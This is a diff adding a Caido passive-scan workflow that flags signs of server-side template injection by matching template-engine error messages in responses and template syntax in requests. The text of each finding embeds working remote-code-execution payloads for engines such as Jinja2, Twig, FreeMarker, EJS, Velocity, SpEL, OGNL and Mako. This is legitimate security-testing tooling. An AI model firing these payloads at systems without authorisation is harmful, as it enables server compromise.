@@ -1,0 +1,185 @@
+{
+  "description": "Detects server-side template injection indicators: template engine error messages in responses and template syntax patterns in request parameters",
+  "edition": 2,
+  "graph": {
+    "edges": [
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 2
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 3
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "false",
+          "node_id": 3
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "exec",
+          "node_id": 4
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "true",
+          "node_id": 3
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 5
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "true",
+          "node_id": 5
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 4
+        }
+      },
+      {
+        "source": {
+          "exec_alias": "false",
+          "node_id": 5
+        },
+        "target": {
+          "exec_alias": "exec",
+          "node_id": 1
+        }
+      }
+    ],
+    "nodes": [
+      {
+        "alias": "passive_end",
+        "definition_id": "caido/passive-end",
+        "display": {
+          "x": 0,
+          "y": 285
+        },
+        "id": 1,
+        "inputs": [],
+        "name": "Passive End",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "on_intercept_response",
+        "definition_id": "caido/on-intercept-response",
+        "display": {
+          "x": 0,
+          "y": 10
+        },
+        "id": 2,
+        "inputs": [],
+        "name": "On Intercept Response",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "in_scope",
+        "definition_id": "caido/in-scope",
+        "display": {
+          "x": 0,
+          "y": 85
+        },
+        "id": 3,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$on_intercept_response.request",
+              "kind": "ref"
+            }
+          }
+        ],
+        "name": "In Scope",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "javascript",
+        "definition_id": "caido/http-code-js",
+        "display": {
+          "x": 0,
+          "y": 205
+        },
+        "id": 4,
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$on_intercept_response.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$on_intercept_response.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "code",
+            "value": {
+              "data": "/**\n * OpenHunt Detection: SSTI Indicator\n * ID: hunt-ssti-indicator\n * Category: Injection\n * Colour: #ef4444\n * Dedup: per-host-path\n * Skill refs: ~/.claude/skills/server-side-template-injection/\n * Community overlap: none\n */\n/**\n * Case-insensitive header lookup helper.\n * Caido SDK getHeaders() returns original-case keys (e.g. Content-Type, X-Powered-By).\n * This helper normalises them to lowercase for consistent access.\n */\nfunction lowerHeaders(hdrs) {\n  const out = {};\n  const keys = Object.keys(hdrs);\n  for (let i = 0; i < keys.length; i++) {\n    out[keys[i].toLowerCase()] = hdrs[keys[i]];\n  }\n  return out;\n}\n\nexport async function run({ request, response }, sdk) {\n  if (!response) return;\n\n  const host = request.getHost();\n  const path = request.getPath();\n  const method = request.getMethod();\n  const query = request.getQuery() ?? '';\n  const reqBody = request.getBody()?.toText() ?? '';\n  const code = response.getCode();\n  const respHeaders = lowerHeaders(response.getHeaders());\n  const respContentType = (respHeaders['content-type']?.[0] ?? '').toLowerCase();\n  const respBody = response.getBody()?.toText() ?? '';\n\n  if ((response.getBody()?.length ?? 0) > 500000) return;\n\n  // Skip binary content types\n  if (\n    respContentType.includes('image/') ||\n    respContentType.includes('audio/') ||\n    respContentType.includes('video/') ||\n    respContentType.includes('font/') ||\n    respContentType.includes('application/pdf') ||\n    respContentType.includes('application/zip') ||\n    respContentType.includes('application/octet-stream')\n  ) return;\n\n  const findings = [];\n\n  // =========================================================================\n  // PRONG A: Response body template engine error patterns\n  // =========================================================================\n\n  // --- Detection A1: Jinja2 / Python errors ---\n  const jinja2Patterns = [\n    { re: /jinja2\\.exceptions\\./i, name: 'Jinja2 jinja2.exceptions' },\n    { re: /UndefinedError:/i, name: 'Jinja2 UndefinedError' },\n    { re: /TemplateSyntaxError:/i, name: 'Jinja2/Twig TemplateSyntaxError' },\n    { re: /werkzeug\\.exceptions\\./i, name: 'Werkzeug exception (Jinja2/Flask)' },\n    { re: /jinja2\\.TemplateNotFound/i, name: 'Jinja2 TemplateNotFound' },\n  ];\n\n  for (const { re, name } of jinja2Patterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Jinja2/Python',\n        detail: `Response contains Jinja2/Python template engine error: ${name}\\nTemplate engine is processing user input\\nTest with: {{7*7}} → 49, {{config}}, {{self.__class__.__mro__[1].__subclasses__()}}`,\n        confidence: 'High',\n        engine: 'Jinja2',\n        slug: 'jinja2',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A2: Twig (PHP) errors ---\n  const twigPatterns = [\n    { re: /Twig_Error_Syntax/i, name: 'Twig_Error_Syntax (Twig 1.x)' },\n    { re: /Twig\\\\Error\\\\SyntaxError/i, name: 'Twig\\\\Error\\\\SyntaxError (Twig 2/3)' },\n    { re: /Twig\\\\Error\\\\RuntimeError/i, name: 'Twig\\\\Error\\\\RuntimeError' },\n    { re: /Twig_Error_Runtime/i, name: 'Twig_Error_Runtime (Twig 1.x)' },\n    { re: /\\btwig\\b.*\\bsyntax\\b/i, name: 'Twig syntax error (generic)' },\n  ];\n\n  for (const { re, name } of twigPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Twig (PHP)',\n        detail: `Response contains Twig template engine error: ${name}\\nTest with: {{7*7}} → 49, {{_self.env.registerUndefinedFilterCallback(\"exec\")}}, {{[\"id\"]|filter(\"system\")}}`,\n        confidence: 'High',\n        engine: 'Twig',\n        slug: 'twig',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A3: FreeMarker (Java) errors ---\n  const freemarkerPatterns = [\n    { re: /freemarker\\.core\\.ParseException/i, name: 'FreeMarker ParseException' },\n    { re: /freemarker\\.core\\.InvalidReferenceException/i, name: 'FreeMarker InvalidReferenceException' },\n    { re: /FTL stack trace/i, name: 'FreeMarker FTL stack trace' },\n    { re: /freemarker\\.template\\./i, name: 'FreeMarker freemarker.template exception' },\n  ];\n\n  for (const { re, name } of freemarkerPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — FreeMarker (Java)',\n        detail: 'Response contains FreeMarker template engine error: ' + name + '\\nTest with: ${7*7} → 49, <#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"id\")}',\n        confidence: 'High',\n        engine: 'FreeMarker',\n        slug: 'freemarker',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A4: ERB / Ruby on Rails errors ---\n  const erbPatterns = [\n    { re: /SyntaxError.*\\.erb/i, name: 'Ruby ERB SyntaxError' },\n    { re: /ActionView::Template::Error/i, name: 'Rails ActionView::Template::Error' },\n    { re: /NoMethodError.*erb/i, name: 'Ruby ERB NoMethodError' },\n    { re: /ActionView::SyntaxErrorInTemplate/i, name: 'Rails SyntaxErrorInTemplate' },\n  ];\n\n  for (const { re, name } of erbPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — ERB/Ruby',\n        detail: `Response contains ERB/Ruby template engine error: ${name}\\nTest with: <%=7*7%> → 49, <%=\\`id\\`%> for RCE`,\n        confidence: 'High',\n        engine: 'ERB',\n        slug: 'erb',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A5: EJS (Node.js) errors ---\n  const ejsPatterns = [\n    { re: /EJSError:/i, name: 'EJS EJSError' },\n    { re: /ejs\\.TemplateError/i, name: 'EJS TemplateError' },\n    { re: /Could not find (matching|closing) tag for/i, name: 'EJS tag mismatch' },\n  ];\n\n  for (const { re, name } of ejsPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — EJS (Node.js)',\n        detail: `Response contains EJS template engine error: ${name}\\nTest with: <%=7*7%> → 49, <%- global.process.mainModule.require('child_process').execSync('id') %>`,\n        confidence: 'High',\n        engine: 'EJS',\n        slug: 'ejs',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A6: Handlebars (Node.js) errors ---\n  const handlebarsPatterns = [\n    { re: /Handlebars: Access has been denied/i, name: 'Handlebars prototype access denial' },\n    { re: /handlebars\\.RuntimeError/i, name: 'Handlebars RuntimeError' },\n    { re: /handlebars\\.Exception/i, name: 'Handlebars Exception' },\n    { re: /You don't have permission to access \"[^\"]*\" on this server/i, name: 'Handlebars sandboxed property access' },\n  ];\n\n  for (const { re, name } of handlebarsPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Handlebars (Node.js)',\n        detail: `Response contains Handlebars template engine error: ${name}\\nTest with: {{7*7}} → 49 (if sandbox bypass works), {{#with \"s\" as |string|}}\\n{{#with \"e\"}}\\n{{#with split as |conslist|}}\\n{{this.pop}}\\n{{this.push (lookup string.sub \"constructor\")}}\\n{{/with}}\\n{{/with}}\\n{{/with}}`,\n        confidence: 'High',\n        engine: 'Handlebars',\n        slug: 'handlebars',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A7: Smarty (PHP) errors ---\n  const smartyPatterns = [\n    { re: /Smarty error:/i, name: 'Smarty error' },\n    { re: /SmartyCompilerException/i, name: 'SmartyCompilerException' },\n    { re: /Smarty_Compiler\\./i, name: 'Smarty_Compiler exception' },\n  ];\n\n  for (const { re, name } of smartyPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Smarty (PHP)',\n        detail: `Response contains Smarty template engine error: ${name}\\nTest with: {7*7} → 49, {php}echo shell_exec(\"id\");{/php} (deprecated but sometimes works)`,\n        confidence: 'High',\n        engine: 'Smarty',\n        slug: 'smarty',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A8: Thymeleaf (Java/Spring) errors ---\n  const thymeleafPatterns = [\n    { re: /org\\.thymeleaf\\./i, name: 'Thymeleaf org.thymeleaf exception' },\n    { re: /TemplateProcessingException/i, name: 'Thymeleaf TemplateProcessingException' },\n    { re: /org\\.thymeleaf\\.exceptions\\./i, name: 'Thymeleaf exception class' },\n  ];\n\n  for (const { re, name } of thymeleafPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Thymeleaf (Java/Spring)',\n        detail: `Response contains Thymeleaf template engine error: ${name}\\nTest with: __${'{T(java.lang.Runtime).getRuntime().exec(\"id\")}'}__ (Spring expression), ${'{7*7}'}`,\n        confidence: 'High',\n        engine: 'Thymeleaf',\n        slug: 'thymeleaf',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A9: Mako (Python) errors ---\n  const makoPatterns = [\n    { re: /mako\\.exceptions\\./i, name: 'Mako mako.exceptions' },\n    { re: /MakoException/i, name: 'Mako MakoException' },\n    { re: /mako\\.template\\./i, name: 'Mako mako.template exception' },\n  ];\n\n  for (const { re, name } of makoPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Mako (Python)',\n        detail: 'Response contains Mako template engine error: ' + name + '\\nTest with: ${7*7} → 49, <%\\nimport os\\nx=os.popen(\\'id\\').read()\\n%>${x}',\n        confidence: 'High',\n        engine: 'Mako',\n        slug: 'mako',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A10: Nunjucks (Node.js) errors ---\n  if (/Template render error/i.test(respBody) && /nunjucks/i.test(respBody)) {\n    findings.push({\n      title: 'DETECT: SSTI Error — Nunjucks (Node.js)',\n      detail: 'Response contains Nunjucks template render error\\nTest with: {{7*7}} → 49, {{range.constructor(\"return global.process.mainModule.require(\\'child_process\\').execSync(\\'id\\')\")()}}',\n      confidence: 'High',\n      engine: 'Nunjucks',\n      slug: 'nunjucks',\n    });\n  }\n\n  // --- Detection A11: Apache Velocity (Java) errors ---\n  const velocityPatterns = [\n    { re: /org\\.apache\\.velocity\\./i, name: 'Velocity org.apache.velocity exception' },\n    { re: /VelocityException/i, name: 'Velocity VelocityException' },\n    { re: /ParseErrorException.*velocity/i, name: 'Velocity ParseErrorException' },\n  ];\n\n  for (const { re, name } of velocityPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Apache Velocity (Java)',\n        detail: `Response contains Velocity template engine error: ${name}\\nTest with: #set($x 7*7)$x → 49, #set($e=\"e\")$e.getClass().forName(\"java.lang.Runtime\").getMethod(\"exec\",\"\".class).invoke($e.getClass().forName(\"java.lang.Runtime\").getMethod(\"getRuntime\").invoke(null),\"id\")`,\n        confidence: 'High',\n        engine: 'Velocity',\n        slug: 'velocity',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A12: OGNL / Struts errors ---\n  const ognlPatterns = [\n    { re: /ognl\\.OgnlException/i, name: 'OGNL OgnlException (Struts)' },\n    { re: /ValueStack/i, name: 'Struts ValueStack reference' },\n    { re: /com\\.opensymphony\\.xwork2\\./i, name: 'Struts xwork2 exception' },\n  ];\n\n  for (const { re, name } of ognlPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — OGNL/Struts',\n        detail: `Response contains OGNL/Struts expression error: ${name}\\nTest with: %{7*7} → 49, %{@java.lang.Runtime@getRuntime().exec(\"id\")} (CVE-2017-5638 style)`,\n        confidence: 'High',\n        engine: 'OGNL',\n        slug: 'ognl',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A13: Java EL errors ---\n  const elPatterns = [\n    { re: /javax\\.el\\.ELException/i, name: 'Java EL ELException' },\n    { re: /ELParseException/i, name: 'Java EL ELParseException' },\n    { re: /jakarta\\.el\\.ELException/i, name: 'Jakarta EL ELException' },\n  ];\n\n  for (const { re, name } of elPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Java EL',\n        detail: 'Response contains Java Expression Language error: ' + name + '\\nTest with: ${7*7} → 49, ${\"\".class.forName(\"java.lang.Runtime\")}',\n        confidence: 'High',\n        engine: 'Java EL',\n        slug: 'javaeel',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A14: Spring SpEL errors ---\n  const spelPatterns = [\n    { re: /org\\.springframework\\.expression\\./i, name: 'Spring SpEL org.springframework.expression' },\n    { re: /SpelParseException/i, name: 'Spring SpelParseException' },\n    { re: /SpelEvaluationException/i, name: 'Spring SpelEvaluationException' },\n  ];\n\n  for (const { re, name } of spelPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Spring SpEL',\n        detail: 'Response contains Spring SpEL error: ' + name + '\\nTest with: ${7*7} → 49, ${T(java.lang.Runtime).getRuntime().exec(\"id\")}',\n        confidence: 'High',\n        engine: 'SpEL',\n        slug: 'spel',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A15: Pug/Jade (Node.js) errors ---\n  const pugPatterns = [\n    { re: /PugException/i, name: 'Pug PugException' },\n    { re: /jade.*unexpected token/i, name: 'Jade unexpected token' },\n    { re: /pug.*unexpected token/i, name: 'Pug unexpected token' },\n  ];\n\n  for (const { re, name } of pugPatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Pug/Jade (Node.js)',\n        detail: `Response contains Pug/Jade template engine error: ${name}\\nTest with: #{7*7} → 49`,\n        confidence: 'High',\n        engine: 'Pug',\n        slug: 'pug',\n      });\n      break;\n    }\n  }\n\n  // --- Detection A16: Go template errors ---\n  const goTemplatePatterns = [\n    { re: /template:\\s+[\\w\\-]+:\\d+:/i, name: 'Go template: parse error' },\n    { re: /execute template/i, name: 'Go template execute error' },\n    { re: /html\\/template.*error/i, name: 'Go html/template error' },\n  ];\n\n  for (const { re, name } of goTemplatePatterns) {\n    if (re.test(respBody)) {\n      findings.push({\n        title: 'DETECT: SSTI Error — Go Templates',\n        detail: `Response contains Go template engine error: ${name}\\nTest with: {{7*7}} → 49, {{.}} to dump context`,\n        confidence: 'Medium',\n        engine: 'Go',\n        slug: 'go',\n      });\n      break;\n    }\n  }\n\n  // =========================================================================\n  // PRONG B: Template syntax in request parameters\n  // =========================================================================\n\n  // URL-decode form body and query so template syntax like {{7*7}} is recognised\n  let decodedBody = reqBody;\n  try {\n    if (/%[0-9a-fA-F]{2}/.test(reqBody)) {\n      decodedBody = decodeURIComponent(reqBody.replace(/\\+/g, ' '));\n    }\n  } catch (_) { /* keep raw */ }\n  let decodedQuery = query;\n  try {\n    if (/%[0-9a-fA-F]{2}/.test(query)) {\n      decodedQuery = decodeURIComponent(query.replace(/\\+/g, ' '));\n    }\n  } catch (_) { /* keep raw */ }\n  const fullInput = decodedQuery + ' ' + decodedBody;\n\n  const templateSyntaxPatterns = [\n    { re: /\\{\\{.{1,100}\\}\\}/, name: '{{...}} Jinja2/Twig/Handlebars/Nunjucks syntax' },\n    { re: /\\$\\{.{1,100}\\}/, name: '${...} EL/SpEL/FreeMarker/EJS syntax' },\n    { re: /<#.{1,100}>/, name: '<#...> FreeMarker directive syntax' },\n    { re: /<%=.{1,100}%>/, name: '<%=...%> ERB/EJS/JSP syntax' },\n    { re: /#\\{.{1,100}\\}/, name: '#{...} Ruby/Pug interpolation syntax' },\n    { re: /%\\{.{1,100}\\}/, name: '%{...} Velocity/OGNL expression syntax' },\n    { re: /<%\\s*import\\s+os\\s*%>/, name: '<%...%> Mako Python block with os import' },\n  ];\n\n  for (const { re, name } of templateSyntaxPatterns) {\n    if (re.test(fullInput)) {\n      // Only flag if response suggests the input was processed (not a static 200 pass-through)\n      // Meaningful signals: error responses, redirects, or response with template-looking content\n      const inputProcessed = code >= 400 || code === 302 || code === 301 ||\n        /\\{\\{|\\$\\{|<%|<#/.test(respBody) === false;\n\n      if (inputProcessed) {\n        findings.push({\n          title: `DETECT: SSTI — Template Syntax in Request (${name})`,\n          detail: `Request contains template syntax pattern: ${name}\\nHTTP Status: ${code}\\nIf the application renders user input through a template engine, this may trigger evaluation\\nTest: send {{7*7}} and check if response contains 49`,\n          confidence: code >= 400 ? 'Medium' : 'Low',\n          engine: 'Unknown (request pattern)',\n          slug: 'reqsyntax',\n        });\n        break;\n      }\n    }\n  }\n\n  // =========================================================================\n  // Create findings (separate dedup keys for error-based vs input-based)\n  // =========================================================================\n\n  for (const f of findings) {\n    const dedupeKey = `detect:hunt-ssti-indicator:${host}:${path}:${f.slug}`;\n\n    await sdk.findings.create({\n      title: f.title,\n      description: `Host: ${host}\\nPath: ${path}\\nMethod: ${method}\\nHTTP Status: ${code}\\nEngine: ${f.engine}\\nConfidence: ${f.confidence}\\n${f.detail}\\nSkill: ~/.claude/skills/server-side-template-injection/`,\n      reporter: 'openhunt-detect',\n      request,\n      dedupeKey: dedupeKey,\n    });\n  }\n}\n",
+              "kind": "string"
+            }
+          }
+        ],
+        "name": "SSTI Indicator",
+        "version": "0.1.0"
+      },
+      {
+        "alias": "matches_httpql",
+        "definition_id": "caido/httpql-matches",
+        "version": "0.2.0",
+        "name": "Matches HTTPQL",
+        "id": 5,
+        "display": {
+          "x": 0,
+          "y": 125
+        },
+        "inputs": [
+          {
+            "alias": "request",
+            "value": {
+              "data": "$on_intercept_response.request",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "response",
+            "value": {
+              "data": "$on_intercept_response.response",
+              "kind": "ref"
+            }
+          },
+          {
+            "alias": "query",
+            "value": {
+              "data": "resp.raw.ncont:\"content-type: image/\" AND resp.raw.ncont:\"content-type: audio/\" AND resp.raw.ncont:\"content-type: video/\" AND resp.raw.ncont:\"content-type: font/\" AND resp.raw.ncont:\"content-type: application/pdf\" AND resp.raw.ncont:\"content-type: application/zip\" AND resp.raw.ncont:\"content-type: application/octet-stream\"",
+              "kind": "string"
+            }
+          }
+        ]
+      }
+    ]
+  },
+  "id": "b2c3d4e5-f6a7-4b8c-9d0e-1f2a3b4c5d6e",
+  "kind": "passive",
+  "name": "SSTI Indicator"
+}
